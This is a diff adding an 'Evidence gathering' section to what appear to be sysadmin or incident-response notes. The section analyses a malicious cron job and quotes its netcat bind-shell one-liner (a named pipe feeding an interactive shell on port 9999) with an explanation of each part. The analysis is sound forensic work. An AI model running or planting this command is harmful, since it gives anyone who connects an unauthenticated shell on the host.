@@ -30,3 +30,19 @@ To check root privileges, sign in as `_username_` and run `sudo ls -la /root`
 To ensure we don't accidentally use the previously logged in person's account, add an account timeout:
 1. edit `~/.bash_profile` and add `TMOUT=300` to set the timeout to 5 minutes (300 seconds)
 2. `source ~/.bash_profile`
+
+# Evidence gathering
+Uses cronie for task scheduling
+
+`/tmp/f`
+From checking `journalctl` we can see that every minute a cron job is ran which does the following command:
+
+` (   rm -f /tmp/f; mkfifo /tmp/f ; cat /tmp/f | /bin/sh -i 2>&1 | nc -l -p 9999 > /tmp/f) `
+
+`/tmp/f` is a [named pipe](https://www.howtoforge.com/linux-mkfifo-command/).
+`nc` is a [utility for sending raw data](https://www.computerhope.com/unix/nc.htm) over a network.
+`nc -l` is used to listen for a connection, and according to Computer Hope, it is an error to use it with `-p`. The command should probably look like `nc -l 9999`.
+
+`/bin/sh -i` opens an interactive shell. The `2>&1` combines `stderr` and `stdout` into `stdout` per [Stack](https://stackoverflow.com/questions/818255/in-the-shell-what-does-21-mean).
+
+According to [Computer Hope](https://www.computerhope.com/unix/nc.htm), this line allows anyone connected to execute arbitrary commands.
